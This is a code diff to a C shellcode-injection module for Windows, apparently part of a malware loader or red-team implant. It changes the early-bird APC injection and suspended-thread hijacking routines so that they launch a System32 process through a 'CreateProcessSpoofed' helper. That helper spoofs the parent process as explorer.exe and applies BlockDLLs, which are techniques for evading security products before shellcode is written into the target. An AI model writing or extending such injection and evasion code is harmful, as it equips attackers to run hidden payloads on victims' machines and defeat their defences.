@@ -12,6 +12,7 @@
 
 #include "injection.h"
 #include "syscalls.h"
+#include "evasion.h"
 #include <tlhelp32.h>
 #include <stdio.h>
 
@@ -157,8 +158,8 @@ BOOL InjectShellcodeSyscall(IN HANDLE hProcess, IN PBYTE pShellcode, IN SIZE_T s
 BOOL EarlyBirdApcInject(IN PBYTE pShellcode, IN SIZE_T sSizeOfShellcode, IN LPCSTR lpTargetProcess) {
 
     CHAR                lpPath[MAX_PATH * 2]    = { 0 };
+    CHAR                lpCmd[MAX_PATH * 2]     = { 0 };
     CHAR                WnDr[MAX_PATH]          = { 0 };
-    STARTUPINFOA        Si                      = { .cb = sizeof(STARTUPINFOA) };
     PROCESS_INFORMATION Pi                      = { 0 };
     PVOID               pRemoteAddr             = NULL;
     SIZE_T              sBytesWritten           = 0;
@@ -169,9 +170,11 @@ BOOL EarlyBirdApcInject(IN PBYTE pShellcode, IN SIZE_T sSizeOfShellcode, IN LPCS
         return FALSE;
 
     sprintf(lpPath, "%s\\System32\\%s", WnDr, lpTargetProcess);
+    strcpy(lpCmd, lpPath);
 
-    // Create process in DEBUG state (paused at entry point)
-    if (!CreateProcessA(NULL, lpPath, NULL, NULL, FALSE, DEBUG_PROCESS, NULL, NULL, &Si, &Pi))
+    // Create process in DEBUG state (paused at entry point) with spoofed
+    // parent (explorer.exe) and BlockDLLs mitigation when available.
+    if (!CreateProcessSpoofed(NULL, lpCmd, DEBUG_PROCESS, &Pi))
         return FALSE;
 
     // Allocate RW memory in the debugged process
@@ -292,8 +295,8 @@ BOOL LocalShellcodeExecSyscall(IN PBYTE pShellcode, IN SIZE_T sSizeOfShellcode) 
 BOOL ThreadHijackSuspendedInject(IN PBYTE pShellcode, IN SIZE_T sSize, IN LPCSTR lpTargetProcess) {
 
     CHAR                lpPath[MAX_PATH * 2]    = { 0 };
+    CHAR                lpCmd[MAX_PATH * 2]     = { 0 };
     CHAR                WnDr[MAX_PATH]          = { 0 };
-    STARTUPINFOA        Si                      = { .cb = sizeof(STARTUPINFOA) };
     PROCESS_INFORMATION Pi                      = { 0 };
     PVOID               pRemoteAddr             = NULL;
     SIZE_T              sBytesWritten           = 0;
@@ -303,8 +306,9 @@ BOOL ThreadHijackSuspendedInject(IN PBYTE pShellcode, IN SIZE_T sSize, IN LPCSTR
     if (!GetEnvironmentVariableA("WINDIR", WnDr, MAX_PATH))
         return FALSE;
     sprintf(lpPath, "%s\\System32\\%s", WnDr, lpTargetProcess);
+    strcpy(lpCmd, lpPath);
 
-    if (!CreateProcessA(NULL, lpPath, NULL, NULL, FALSE, CREATE_SUSPENDED, NULL, NULL, &Si, &Pi))
+    if (!CreateProcessSpoofed(NULL, lpCmd, CREATE_SUSPENDED, &Pi))
         return FALSE;
 
     pRemoteAddr = VirtualAllocEx(Pi.hProcess, NULL, sSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
